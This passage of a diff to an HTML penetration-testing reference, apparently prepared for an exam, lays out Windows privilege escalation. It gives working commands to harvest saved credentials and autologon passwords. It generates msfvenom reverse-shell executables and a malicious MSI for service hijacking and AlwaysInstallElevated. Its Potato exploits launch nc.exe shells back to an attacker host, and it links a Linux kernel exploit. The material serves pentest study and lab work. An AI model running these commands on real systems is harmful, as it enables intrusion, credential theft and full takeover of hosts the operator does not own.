Snap →</button> <button type="button" onclick="openRef('ref-12-27-application-language-plugin-hijacking')">12.27 App hijack →</button></td><td><button type="button" onclick="openRef('ref-13-0-v16-windows-post-shell-workflow')">13.1 Installed / custom applications →</button></td></tr><tr><td>11. Re-enumerate after context change</td><td><button type="button" onclick="openRef('ref-10-2-linux-internal-enumeration-advanced')">10.2 Linux internal enumeration — advanced →</button></td><td><button type="button" onclick="openRef('ref-13-14-windows-privesc-decision-tree')">13.15 Windows privesc decision tree →</button></td></tr><tr><td>12. Kernel / driver / CVE LAST</td><td><button type="button" onclick="openRef('ref-12-28-kernel-driver-package-cve-triage')">12.28 Kernel / driver / package CVE triage →</button></td><td><button type="button" onclick="openRef('ref-13-12-kernel-driver-cve-triage')">13.14 Kernel / driver CVE triage →</button></td></tr></table></div><details id="ref-12-1-copy-fail-cve-2026-31431"><summary>⚠ 12.1 Copy Fail --- CVE-2026-31431</summary><ul><li>Theori PoC: <a data-pre-exam-only href="https://github.com/theori-io/copy-fail-CVE-2026-31431" target="_blank" rel="noopener noreferrer">https://github.com/theori-io/copy-fail-CVE-2026-31431 ↗</a></li><li>Alternate Python PoC: <a data-pre-exam-only href="https://github.com/danielino/copy-fail-CVE-2026-31431/blob/main/copy_fail_exp.py" target="_blank" rel="noopener noreferrer">https://github.com/danielino/copy-fail-CVE-2026-31431/blob/main/copy_fail_exp.py ↗</a></li></ul><p>Linux kernel local privilege escalation research/PoCs. Verify the exact kernel/distro build and prerequisites.</p><p><b>UNVERIFIED / triage only — verify before use.</b> Affected (per the PoC repos): kernels from 4.14; fixed in 5.10.254 / 5.15.204 / 6.1.170 / 6.6.137 / 6.12.85 — confirm the exact fixed kernel for the target distro against NVD before use. Check first: <code>uname -r; lsmod | grep algif_aead</code> (the <code>AF_ALG</code>/<code>algif_aead</code> path is a prerequisite). The <code>danielino</code> fork is unverified vs the Theori PoC — treat it as unverified.</p><pre class="ref-code"><code class="language-bash"># No verified runnable invocation is recorded in this file — do not start here
 # on a version match alone. If the gate above passes, work from the Theori repo:
 git clone https://github.com/theori-io/copy-fail-CVE-2026-31431
 cd copy-fail-CVE-2026-31431
@@ -13958,7 +13958,67 @@ Public reproducer matches target?
 2. What exact input/file/path do I control?
 3. What causes the privileged process to consume my input?
 4. What minimal test proves the control without breaking the host?
-</code></pre><p>If you cannot answer <strong>1–3</strong>, keep enumerating instead of exploiting.</p></details><hr/><details id="ref-13-1-automated-tools-run-these-first"><summary>⚙ 13.1 Automated Tools --- Run These First</summary><pre class="ref-code"><code class="language-powershell"># ARCH CHECK FIRST — before running any binary (a 32-bit target gets the wrong
+</code></pre><p>If you cannot answer <strong>1–3</strong>, keep enumerating instead of exploiting.</p></details><hr/><span id="ref-c5-i-have-a-windows-shell-what-now-privesc"></span><h2 id="ref-13-privilege-escalation-windows-every-vector">13. PRIVILEGE ESCALATION --- WINDOWS (EVERY VECTOR)</h2><p><b>Windows privilege escalation — every vector, in order.</b> Start at 13.1, walk down one vector at a time, and park any branch missing privileged context, a controllable object, or a trigger. Kernel and driver CVEs are last, at 13.14.</p><details id="ref-13-0-v16-windows-post-shell-workflow"><summary>➜ 13.1 Windows PrivEsc Situational Awareness --- ALWAYS START HERE</summary><p><b>Check:</b> identity, privileges, groups, build, patch level, network and listeners. <b>Read:</b> who you are decides which vectors exist. <b>Signal:</b> a privileged group, a sensitive privilege, or a non-default application. Validate before exploiting anything.</p><p><code>[WIN:WORKFLOW] [WIN:TREE] [WIN:SHELL]</code></p><blockquote><p><strong>CORE:</strong> The purpose of this workflow is to prevent two common mistakes: running automated enumeration without reading it, and jumping to kernel/CVE exploitation before checking simpler privilege, credential, service and task paths.</p></blockquote><pre class="ref-code"><code class="language-text">WINDOWS SHELL
+  ↓
+BASELINE identity / privileges / OS / network
+  ↓
+QUICK FILESYSTEM TRIAGE (C:\, Users, Program Files, ProgramData)
+  ↓
+PRIVESCHECK / WINPEAS / SEATBELT → SAVE OUTPUT → READ IT
+  ↓
+CREDENTIALS / HISTORY / CONFIG / SAVED CREDS
+  ↓
+TOKEN PRIVILEGES
+  ↓
+SERVICES → TASKS → AUTORUNS / INSTALLER POLICY
+  ↓
+LOCAL-ONLY LISTENERS + NON-DEFAULT SOFTWARE / CUSTOM BINARIES
+  ↓
+EXACT HYPOTHESIS: privileged actor + controlled object + trigger
+  ↓
+VALIDATE → EXPLOIT
+  ↓
+NEW IDENTITY? START THIS LOOP AGAIN
+  ↓
+DRIVER / KERNEL / PATCH CVE LAST
+</code></pre><h3>Baseline</h3><pre class="ref-code"><code class="language-cmd">whoami /all
+hostname
+systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"System Type"
+ipconfig /all
+route print
+netstat -ano
+net user %USERNAME%
+net localgroup administrators
+</code></pre><span id="ref-13-0-filesystem-triage"></span><h3>Fast filesystem triage</h3><pre class="ref-code"><code class="language-cmd">dir C:\ /a
+tree /F /A C:\Users
+dir "C:\Program Files"
+dir "C:\Program Files (x86)" 2&gt;nul
+dir C:\ProgramData /a
+</code></pre><p>Focus on non-default folders, other readable user profiles, application data, custom services, web roots, backup/config files and anything that explains an installed process/listener.</p><h3>Automated pass — output is evidence, not decoration</h3><pre class="ref-code"><code class="language-powershell">powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "& { . .\PrivescCheck.ps1; Invoke-PrivescCheck -Report TXT,HTML }"
+# PowerUp (PowerSploit) — legacy supplementary checks
+powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "& { . .\PowerUp.ps1; Invoke-AllChecks }" | Tee-Object powerup.txt
+# Use the matching WinPEAS build: winpeasx64.exe on 64-bit, winpeasx86.exe
+# on 32-bit — check [System.Environment]::Is64BitOperatingSystem first.
+.\winpeasx64.exe -a -e | Tee-Object winpeas.txt
+.\Seatbelt.exe -group=all &gt; seatbelt.txt
+</code></pre><p>Read saved output in this order: credentials → privileges → services → tasks → registry/installer/autoruns → installed applications/internal listeners → patch/kernel suggestions.</p><p><strong>PowerUp note:</strong> PowerUp is part of the PowerSploit collection. Treat its output as leads, not proof; manually verify service permissions, writable paths, registry settings and trigger conditions before attempting privilege escalation.</p><h3>Credential pass</h3><pre class="ref-code"><code class="language-cmd">cmdkey /list
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
+for /d %u in (C:\Users\*) do @type "%u\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt" 2&gt;nul
+dir /s /b C:\Windows\Panther\*unattend* 2&gt;nul
+dir /s /b C:\inetpub\wwwroot\web.config 2&gt;nul
+</code></pre><p>Also inspect service/application configuration under Program Files/ProgramData/AppData and readable profiles. A newly recovered credential must immediately enter the Credential Debt/fan-out workflow.</p><h3>Services and tasks</h3><pre class="ref-code"><code class="language-powershell">Get-CimInstance Win32_Service | Select-Object Name,StartName,State,StartMode,PathName
+schtasks /query /fo LIST /v
+Get-ScheduledTask | Select-Object TaskName,TaskPath,State
+</code></pre><p>For each candidate verify: privileged account → writable binary/config/directory/ACL → ability to start/restart/trigger (or a predictable natural trigger).</p><h3>Local-only listeners and software</h3><pre class="ref-code"><code class="language-powershell">Get-NetTCPConnection -State Listen | Sort-Object LocalPort | Format-Table LocalAddress,LocalPort,OwningProcess
+Get-Process | Select-Object Id,ProcessName,Path
+Get-ItemProperty HKLM:\Software\Microsoft\Windows\CurrentVersion\Uninstall\* 2&gt;$null | Select DisplayName,DisplayVersion,InstallLocation
+Get-ItemProperty HKLM:\Software\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall\* 2&gt;$null | Select DisplayName,DisplayVersion,InstallLocation
+</code></pre><p>If a service only listens on loopback, test it from the target itself and correlate the PID with the application/config. Do not ignore a high-value service merely because Kali cannot reach it directly.</p><h3>Re-enumeration trigger</h3><pre class="ref-code"><code class="language-text">NEW USER / NEW GROUP / ADMIN / SYSTEM / NEW CREDENTIAL / NEW ROUTE
+  → whoami /all again
+  → repeat credential visibility checks
+  → repeat listeners/services/tasks
+  → if domain joined, re-enumerate AD with the new identity
+</code></pre><h3>Kernel / driver / missing patch</h3><p>Last resort after the higher-signal configuration paths. Confirm exact build, architecture, patch level, driver/component, exploit prerequisites and crash/recovery plan before testing.</p></details><details id="ref-13-1-automated-tools-run-these-first"><summary>⚙ 13.2 Automated Enumeration --- Run, Then Manually Validate</summary><p><b>Check:</b> WinPEAS, PrivescCheck, Seatbelt, SharpUp and Watson, output saved to files. <b>Read:</b> credentials first, then privileges, services, tasks and registry. <b>Signal:</b> a finding you can manually prove — a red line alone is a lead, not proof.</p><pre class="ref-code"><code class="language-powershell"># ARCH CHECK FIRST — before running any binary (a 32-bit target gets the wrong
 # binary if you run winpeasx64.exe first and read this note afterwards):
 [System.Environment]::Is64BitOperatingSystem   # True = 64-bit, use winpeasx64.exe; False = 32-bit, use winpeasx86.exe
 cd C:\Users\Public  # writable dir FIRST — a reverse shell often starts in System32, where the PrivescCheck report write fails silently
@@ -13988,23 +14048,111 @@ net user
 net localgroup administrators
 </code></pre><p>Architecture was already checked at the top of this block — <code>winpeasx64.exe</code> on 64-bit, <code>winpeasx86.exe</code> on 32-bit. In a non-interactive reverse shell, output that is not redirected scrolls past and cannot be re-read — every tool above saves its output (see the <code>&gt; *.txt</code> / <code>Tee-Object</code> redirections).</p><pre class="ref-code"><code class="language-text">AccessChk
 Process Explorer (GUI only — needs an interactive session)
-Procmon (GUI only — needs an interactive session; the Procmon steps live in 13.9/13.21)
+Procmon (GUI only — needs an interactive session; the Procmon steps live in 13.10)
 LOLBAS
 SharpDPAPI
-</code></pre></details><details id="ref-13-2-services-acl-binary-registry-path"><summary>🛠️ 13.2 Services --- ACL + Binary + Registry + Path</summary><blockquote><p>✅ <strong>EXAM-COMPATIBLE</strong> · ✓ FIRST CHOICE · <code>[REQ:LOCAL_SHELL] [REQ:WRITE_ACCESS] [REQ:TRIGGER]</code></p></blockquote><p><code>[WIN:SERVICE]</code></p><pre class="ref-code"><code class="language-powershell"># Unfiltered, this dumps EVERY service — exclude the two known-low accounts
+</code></pre><span id="ref-13-16-automated-tools-run-these-first-2"></span><h3>Automated Tools --- Manual Checks</h3><p><b>Manual checks that sit beside the automated pass</b> (exact build/architecture, hotfixes, searchsploit triage). Watson notes are above in this section; the local-file PowerUp form is in 13.1.</p><pre class="ref-code"><code class="language-powershell"># ── QUICK MANUAL CHECK (START HERE) ──
+whoami /priv
+whoami /groups
+net user $env:USERNAME
+net localgroup administrators
+systeminfo | findstr /B /C:"OS Name" /C:"OS Version"
+# Exact version/build/architecture (PowerShell):
+Get-CimInstance Win32_OperatingSystem | Select-Object Caption,Version,BuildNumber,OSArchitecture
+[System.Environment]::OSVersion.Version
+Get-HotFix | Sort-Object InstalledOn -Descending | Select-Object -First 20 HotFixID,InstalledOn
+# -First 20 everywhere (13.14 / Tree L): one sample size with a
+# reason — a recent patch can be missed by a First-10 cut.
+# Older Windows fallback: use Get-HotFix above — WMIC is deprecated/absent
+# on newer Windows, do not use wmic qfe.
+
+# ── OS VERSION / BUILD → KNOWN EXPLOIT CHECK ──
+# Use the exact OS edition, version, build, architecture and installed hotfixes.
+# Search for public CVEs/PoCs matching THIS build (not just "Windows").
+# Local Exploit-DB lookup, if searchsploit is available:
+searchsploit "CVE-2021-1675"  # by CVE/MS number, not by marketing version — Exploit-DB titles are keyed by CVE
+# Worked example — replace 10 1909 with THIS host's exact version/build from
+# systeminfo above. The literal <version/build> placeholder cannot be pasted.
+# Cross-check findings: https://www.exploit-db.com/
+# CVE/vendor advisories: https://msrc.microsoft.com/update-guide
+# Verify affected/fixed builds, required privileges, configuration and patch
+# status. A version match alone does NOT prove the host is exploitable.
+# Do not run a PoC until its prerequisites and impact are understood.
+
+# ── WINPEAS / POWERUP / SEATBELT / SHARPUP / WATSON ──
+# Automated pass is above in this section — do not rerun it here.
+# WinPEAS: use the matching build, winpeasx64.exe (64-bit) or
+# winpeasx86.exe (32-bit); check [System.Environment]::Is64BitOperatingSystem.
+# PowerUp: local-file dot-source only — see 13.1:
+#   &amp; { . .\PowerUp.ps1; Invoke-AllChecks }
+# Do NOT IEX-download PowerUp over plain HTTP. Sherlock is deprecated —
+# use Watson / PrivescCheck instead.
+</code></pre></details><details id="ref-13-2-services-acl-binary-registry-path"><summary>🛠️ 13.3 Services --- ACL, Binary, Unquoted Path &amp; Registry</summary><p><b>Check:</b> service account, binary path, quoting, binary and directory ACLs, service ACL and registry values. <b>Read:</b> privileged context plus a controllable object plus a trigger. <b>Signal:</b> all three together — an unquoted path alone proves nothing.</p><blockquote><p>✅ <strong>EXAM-COMPATIBLE</strong> · ✓ FIRST CHOICE · <code>[REQ:LOCAL_SHELL] [REQ:WRITE_ACCESS] [REQ:TRIGGER]</code></p></blockquote><p><code>[WIN:SERVICE]</code></p><pre class="ref-code"><code class="language-powershell"># Unfiltered, this dumps EVERY service — exclude the two known-low accounts
 # (LocalService/NetworkService) and inspect the rest; named service/admin
 # accounts (svc_backup, DOMAIN\svc) are the ones that often own the flaw:
 Get-CimInstance Win32_Service | Where-Object {$_.StartName -notmatch 'LocalService|NetworkService'} |
   Select Name,StartMode,State,StartName,PathName
 Get-CimInstance Win32_Service | Where-Object {$_.PathName -notmatch '"' -and $_.PathName -match ' '} |
   Select Name,PathName,StartName
-# Validate permissions with AccessChk here (not only in 13.17):
+# Validate permissions with AccessChk here (not only in 13.3):
 .\accesschk.exe /accepteula -uwcqv "Authenticated Users" &lt;SERVICE&gt; &gt; accesschk-svc.txt
 .\accesschk.exe /accepteula -uwcqv "Authenticated Users" * &gt; accesschk-all.txt
 
 sc.exe query
 sc.exe qc &lt;SERVICE&gt;
-</code></pre><p>Check:</p><ul><li>[ ] Unquoted service path</li><li>[ ] Writable executable</li><li>[ ] Writable parent directory</li><li>[ ] Weak service ACL</li><li>[ ] Weak registry ACL</li><li>[ ] Change-config/start permissions</li><li>[ ] SYSTEM service account</li><li>[ ] DLL/module dependencies</li></ul><p>Use AccessChk to validate permissions rather than relying only on WinPEAS.</p></details><details id="ref-13-3-scheduled-tasks-autoruns"><summary>📋 13.3 Scheduled Tasks &amp; Autoruns</summary><blockquote><p>✅ <strong>EXAM-COMPATIBLE</strong> · ✓ when SYSTEM/high-privileged target is writable · <code>[REQ:LOCAL_SHELL] [REQ:WRITE_ACCESS] [REQ:TRIGGER]</code></p></blockquote><p><code>[WIN:TASK]</code></p><pre class="ref-code"><code class="language-cmd"># Unfiltered, schtasks dumps EVERY task verbosely — filter for SYSTEM tasks:
+</code></pre><p>Check:</p><ul><li>[ ] Unquoted service path</li><li>[ ] Writable executable</li><li>[ ] Writable parent directory</li><li>[ ] Weak service ACL</li><li>[ ] Weak registry ACL</li><li>[ ] Change-config/start permissions</li><li>[ ] SYSTEM service account</li><li>[ ] DLL/module dependencies</li></ul><p>Use AccessChk to validate permissions rather than relying only on WinPEAS.</p><span id="ref-13-17-service-exploits"></span><h3>Service Exploits</h3><pre class="ref-code"><code class="language-cmd">REM ── PRE-FLIGHT ────────────────────────────────────────────────
+REM Set on Kali first (real values, not placeholders):
+REM   export LHOST=$(ip -4 addr show tun0 2&gt;/dev/null | grep -oP "inet \K[0-9.]+" | head -n 1)
+REM   export LPORT=4444
+REM then: echo $LHOST $LPORT — every $LHOST/$LPORT below uses those values.
+REM ── UNQUOTED SERVICE PATH ────────────────────────────────────
+REM PowerShell (use Get-CimInstance, not WMIC/Get-WmiObject):
+Get-CimInstance Win32_Service | Where-Object {$_.PathName -notmatch '"' -and $_.PathName -match ' '} | Select Name,PathName,StartMode
+
+REM Example: C:\Program Files\Vulnerable App\service.exe
+REM Check icacls on EACH path segment first — a low-priv user usually cannot
+REM write C:\ root; place the payload at the FIRST writable segment:
+REM   icacls C:\ &amp;&amp; icacls "C:\Program Files" &amp;&amp; icacls "C:\Program Files\Vulnerable App"
+REM Try placing payload at: C:\Program Files\Vulnerable.exe
+REM msfvenom runs on KALI — it cannot write to a Windows path. Generate to a
+REM Kali path, transfer the file to the target (§15.2), then place it:
+REM   (Kali) msfvenom -p windows/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f exe -o /tmp/Program.exe
+REM   (target, after transfer) copy /y C:\Users\Public\Program.exe "C:\Program Files\Vulnerable.exe"
+sc start VulnService
+
+REM ── WEAK SERVICE PERMISSIONS ──────────────────────────────────
+.\accesschk.exe /accepteula -uwcqv Users VulnService &gt; accesschk.txt  # Users is a superset of Authenticated Users on a domain host — one scan suffices
+REM The bare `*` scanned ALL services with no output file — unsearchable. Scope
+REM to the service under test and save the output (accesschk.txt).
+REM If SERVICE_ALL_ACCESS or SERVICE_CHANGE_CONFIG:
+REM BACKUP FIRST — record the current config and copy the original binary:
+sc qc VulnService &gt; C:\Windows\Temp\svc-backup.txt
+for /f "tokens=2*" %a in ('type C:\Windows\Temp\svc-backup.txt ^| findstr /C:"BINARY_PATH_NAME"') do set ORIGBIN=%b
+copy /y "%ORIGBIN%" C:\Windows\Temp\svc-orig.exe
+sc config VulnService binPath= "C:\Users\Public\shell.exe"
+sc stop VulnService &amp;&amp; sc start VulnService
+REM RESTORE when done (or if the service breaks) — LIVE commands, not comments:
+REM (pasting this block must actually restore; the old REM-commented version never ran)
+for /f "tokens=2*" %a in ('type C:\Windows\Temp\svc-backup.txt ^| findstr /C:"BINARY_PATH_NAME"') do set ORIGBIN=%b
+sc config VulnService binPath= "%ORIGBIN%"
+copy /y C:\Windows\Temp\svc-orig.exe "%ORIGBIN%"
+sc stop VulnService &amp;&amp; sc start VulnService
+
+REM ── WRITABLE SERVICE BINARY ────────────────────────────────────
+REM Get the REAL service path from sc qc first — C:\path\to\service.exe is a
+REM placeholder that cannot be pasted:
+sc qc VulnService
+icacls "&lt;PathName-from-sc-qc&gt;"
+REM If (W) write access — BACKUP FIRST, same as above:
+REM sc qc VulnService &gt; C:\Windows\Temp\svc-backup.txt
+REM copy /y "&lt;PathName-from-sc-qc&gt;" C:\Windows\Temp\svc-orig.exe
+REM Create shell.exe first — it does not exist yet in this block (the msfvenom
+REM line lives in the unquoted-path block above; repeat it here on Kali):
+REM   (Kali) msfvenom -p windows/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f exe -o /tmp/shell.exe
+REM   (target, after transfer) copy /y C:\Users\Public\shell.exe "&lt;PathName-from-sc-qc&gt;"
+sc stop VulnService &amp;&amp; sc start VulnService
+REM RESTORE: copy /y C:\Windows\Temp\svc-orig.exe "%ORIGBIN%" (parsed from svc-backup.txt above) then restart.
+</code></pre></details><details id="ref-13-3-scheduled-tasks-autoruns"><summary>📋 13.4 Scheduled Tasks &amp; Autoruns</summary><p><b>Check:</b> tasks and autoruns running as SYSTEM or another privileged account. <b>Read:</b> executable, script, arguments and working directory. <b>Signal:</b> a privileged trigger pointing at something you can write.</p><blockquote><p>✅ <strong>EXAM-COMPATIBLE</strong> · ✓ when SYSTEM/high-privileged target is writable · <code>[REQ:LOCAL_SHELL] [REQ:WRITE_ACCESS] [REQ:TRIGGER]</code></p></blockquote><p><code>[WIN:TASK]</code></p><pre class="ref-code"><code class="language-cmd"># Unfiltered, schtasks dumps EVERY task verbosely — filter for SYSTEM tasks:
 Get-ScheduledTask | Where-Object {$_.Principal.UserId -notlike "*$env:USERNAME"} |  # tasks NOT running as you — service accounts included
   Select-Object TaskName,TaskPath,State,@{n='RunAs';e={$_.Principal.UserId}}
 schtasks /query /fo LIST /v
@@ -14015,10 +14163,39 @@ reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnce
 reg query HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnce
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v Userinit
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v Shell
-</code></pre><p>Check:</p><ul><li>[ ] SYSTEM task</li><li>[ ] Writable executable/script</li><li>[ ] Writable working directory</li><li>[ ] DLL/module load</li><li>[ ] User-controlled arguments</li><li>[ ] Startup/logon trigger</li><li>[ ] Registry autorun binary writable</li></ul></details><details id="ref-13-4-token-impersonation-potato-decision-tree"><summary>POTATO 13.4 Token Impersonation / Potato Decision Tree</summary><blockquote><p>✅ <strong>EXAM-COMPATIBLE MANUAL PATH</strong> · ✓ when prerequisites match · <code>[REQ:LOCAL_SHELL] [REQ:PRIVILEGE] [REQ:EXACT_BUILD]</code></p></blockquote><p><code>[WIN:SEIMPERSONATE]</code></p><pre class="ref-code"><code class="language-cmd">whoami /priv
+</code></pre><p>Check:</p><ul><li>[ ] SYSTEM task</li><li>[ ] Writable executable/script</li><li>[ ] Writable working directory</li><li>[ ] DLL/module load</li><li>[ ] User-controlled arguments</li><li>[ ] Startup/logon trigger</li><li>[ ] Registry autorun binary writable</li></ul></details><details id="ref-13-18-registry-alwaysinstallelevated"><summary>📋 13.5 Registry &amp; AlwaysInstallElevated</summary><p><b>Check:</b> installer policy in both hives, autorun and Winlogon values, and writable registry keys a privileged process consumes. <b>Read:</b> AlwaysInstallElevated needs HKCU <b>and</b> HKLM set to 1. <b>Signal:</b> a value you can change that a privileged process will act on.</p><pre class="ref-code"><code class="language-cmd">REM ── ALWAYSINSTALLELEVATED ──────────────────────────────────────
+reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+REM PRE-CHECK: BOTH hives must be 0x1 before an MSI will elevate.
+REM Abort if either value is not 0x1 — the exploit will not work.
+REM Both = 0x1 → create malicious MSI (on Kali), TRANSFER it, then install:
+REM   (Kali) msfvenom -p windows/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f msi -o /tmp/evil.msi
+REM   Transfer /tmp/evil.msi to the target (§15.2) — e.g. to C:\Users\Public\evil.msi —
+REM   and run msiexec from THAT directory. msiexec runs on the target, so the
+REM   file must be on the target first; msfvenom alone never puts it there.
+msiexec /qn /i C:\Users\Public\evil.msi /l*v C:\Users\Public\evil-install.log  # /qn shows nothing on failure — read the log: type C:\Users\Public\evil-install.log
+
+REM ── AUTORUNS WITH WEAK PERMS ───────────────────────────────────
+reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
+reg query HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
+REM Check if any listed binary is writable:
+icacls "C:\path\to\autorun.exe"
+REM If writable → replace with shell
+
+REM ── AUTOLOGON CREDENTIALS ──────────────────────────────────────
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultUserName
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultUserName
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultDomainName  # the password is useless without its domain/user pairing
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultPassword
+REM DefaultPassword outcomes — read them correctly:
+REM   ERROR "The system was unable to find the specified registry key or value"
+REM     = the value is ABSENT (negative result, not a failed check)
+REM   DefaultPassword    REG_SZ    (empty) = the value exists but is empty
+REM   DefaultPassword    REG_SZ    &lt;value&gt; = a stored autologon password (record it, do not reuse blindly)
+</code></pre></details><details id="ref-13-4-token-impersonation-potato-decision-tree"><summary>POTATO 13.6 Token Impersonation / Potato Attacks</summary><p><b>Check:</b> SeImpersonatePrivilege or SeAssignPrimaryTokenPrivilege, exact build, and the service or RPC prerequisite. <b>Read:</b> privilege plus build decides the family. <b>Signal:</b> validate with whoami before anything else.</p><blockquote><p>✅ <strong>EXAM-COMPATIBLE MANUAL PATH</strong> · ✓ when prerequisites match · <code>[REQ:LOCAL_SHELL] [REQ:PRIVILEGE] [REQ:EXACT_BUILD]</code></p></blockquote><p><code>[WIN:SEIMPERSONATE]</code></p><pre class="ref-code"><code class="language-cmd">whoami /priv
 whoami /groups
 # Prerequisite checks the tree asks about — run them HERE, before choosing:
-sc query Spooler   # must be running for PrintSpoofer (see 13.19)
+sc query Spooler   # must be running for PrintSpoofer (see 13.6)
 systeminfo | findstr /B /C:"OS Name" /C:"OS Version"   # build decides the family
 # Spooler stopped + SeImpersonate → GodPotato/RoguePotato/SweetPotato, not PrintSpoofer.
 # No usable RPC/service trigger → privilege alone is not enough; move on.
@@ -14030,22 +14207,111 @@ Windows build
 Service/RPC prerequisites
         ↓
 Select compatible technique
-</code></pre><p>Know the families:</p><pre class="ref-code"><code class="language-text">GodPotato     — invocations in 13.19 (Windows 2012+, SeImpersonate)
-PrintSpoofer  — invocations in 13.19 (Win10/2016/2019, Spooler running)
-RoguePotato   — invocations in 13.19 (Win10 1809+/2019, OXID resolver)
-JuicyPotato   — invocations in 13.19 (older than Win10 1809, per-build CLSID)
-SweetPotato   — invocations in 13.19 (combined EfsRpc and others)
+</code></pre><p>Know the families:</p><pre class="ref-code"><code class="language-text">GodPotato     — invocations in 13.6 (Windows 2012+, SeImpersonate)
+PrintSpoofer  — invocations in 13.6 (Win10/2016/2019, Spooler running)
+RoguePotato   — invocations in 13.6 (Win10 1809+/2019, OXID resolver)
+JuicyPotato   — invocations in 13.6 (older than Win10 1809, per-build CLSID)
+SweetPotato   — invocations in 13.6 (combined EfsRpc and others)
 # Build → family: 14393 (2016) → PrintSpoofer/Juicy; 17763 (1809) → RoguePotato; 19041–19045 (2004–22H2) → RoguePotato; 20348 (2022) → GodPotato/SweetPotato.
-</code></pre><p>Do not assume one Potato works on every Windows release.</p></details><details id="ref-13-5-named-pipes-ipc"><summary>🔌 13.5 Named Pipes / IPC</summary><p><code>[WIN:PIPE]</code></p><pre class="ref-code"><code class="language-cmd">dir \\.\pipe\
-</code></pre><p>PowerShell:</p><pre class="ref-code"><code class="language-powershell">Get-ChildItem \\.\pipe\
-</code></pre><p>Investigate:</p><ul><li>[ ] Pipe name</li><li>[ ] Owning process</li><li>[ ] Security descriptor</li><li>[ ] Client/server role</li><li>[ ] Impersonation</li><li>[ ] Privileged service account</li><li>[ ] Triggerable privileged operation</li></ul><p>Use Procmon/Process Explorer to correlate pipe activity with processes. Pipe NAME alone cannot prove a privesc path — correlate before claiming a finding:</p><pre class="ref-code"><code class="language-powershell"># Correlate each interesting pipe with its owning process and security descriptor:
-# Sysinternals PipeList (pipelist.exe) shows pipe name + instances; handle.exe
-# maps a pipe to its owning PID; Process Explorer shows the pipe's process.
-# Without one of those, record the pipe name as "listed only — owner/PID/SD unknown".
-handle.exe -a 2&gt;$null | Select-String '\\.\pipe\'  # no -p PID: lists ALL pipes with their PIDs, then filter
-Get-Process | Select-Object Id,ProcessName,Path | Sort-Object ProcessName
-# A pipe is only a candidate when you can state: owning process + its account +
-# security descriptor + client/server role + impersonation behaviour.</code></pre></details><details id="ref-13-6-dpapi-credential-stores"><summary>🔑 13.6 DPAPI / Credential Stores</summary><blockquote><p>✅ <strong>EXAM-COMPATIBLE MANUAL ENUMERATION</strong> · △ context-dependent · <code>[REQ:LOCAL_SHELL]</code></p></blockquote><p><code>[WIN:DPAPI]</code></p><p>Inspect:</p><pre class="ref-code"><code class="language-text">Credential Manager
+</code></pre><p>Do not assume one Potato works on every Windows release.</p><span id="ref-13-19-token-impersonation-potato-attacks"></span><h3>Token Impersonation --- Potato Attacks</h3><blockquote><p>✅ <strong>EXAM-COMPATIBLE MANUAL PATH</strong> · ✓ when prerequisites match · <code>[REQ:LOCAL_SHELL] [REQ:PRIVILEGE] [REQ:EXACT_BUILD]</code></p></blockquote><table><thead><tr><th>Tool</th><th>Windows build</th><th>Prerequisite</th></tr></thead><tbody><tr><td>GodPotato</td><td>Windows 2012+</td><td>SeImpersonate / SeAssignPrimaryToken</td></tr><tr><td>PrintSpoofer</td><td>Windows 10 / Server 2016, 2019</td><td>Spooler running; SeImpersonate</td></tr><tr><td>JuicyPotato</td><td>Windows &lt; 10 1809 / Server 2016 and older</td><td>Correct CLSID for the exact OS; SeImpersonate</td></tr><tr><td>RoguePotato</td><td>Windows 10 1809+ / Server 2019</td><td>SeImpersonate; remote OXID resolver reachable</td></tr><tr><td>SweetPotato</td><td>Combined (EfsRpc and others)</td><td>SeImpersonate; matching technique for the build</td></tr></tbody></table><p><b>Validation first:</b> run every Potato with <code>whoami</code> before any reverse shell — a reverse shell only after SYSTEM is proven. Pre-flight on Kali (real values — $LPORT is never exported as a runnable command in the Windows sections otherwise): <code>export LHOST=$(ip -4 addr show tun0 2&gt;/dev/null | grep -oP "inet \K[0-9.]+" | head -n 1); export LPORT=4444; echo $LHOST $LPORT</code>. Every <code>$LHOST/$LPORT</code> below uses those values.</p><pre class="ref-code"><code class="language-powershell"># ── CHECK PRIVILEGES ──
+whoami /priv | findstr "SeImpersonatePrivilege\|SeAssignPrimaryTokenPrivilege"
+# These are held by: IIS AppPool, MSSQL Service, Network Service accounts
+
+# ── GODPOTATO (most universal — Windows 2012+) ──
+.\GodPotato.exe -cmd "cmd /c whoami"
+# Only after whoami proves SYSTEM:
+.\GodPotato.exe -cmd "C:\Users\Public\nc.exe $LHOST $LPORT -e cmd"
+
+# ── PRINTSPOOFER (Windows 10 / Server 2016, 2019) ──
+sc query Spooler    # Must be running
+.\PrintSpoofer.exe -i -c "cmd /c whoami"
+# Only after whoami proves SYSTEM — shell line is IDENTICAL except the command
+# (the old line dropped -i with no explanation; keep the validated form):
+.\PrintSpoofer.exe -i -c "C:\Users\Public\nc.exe $LHOST $LPORT -e cmd"
+
+# ── JUICYPOTATO (Windows &lt; 10 1809 / Server 2016 and older) ──
+# Need the CLSID for THIS exact OS build — {CLSID} is a placeholder, not a value.
+# Look it up in the JuicyPotato CLSID list (ohpe/juicy-potato repo, CLSID folder):
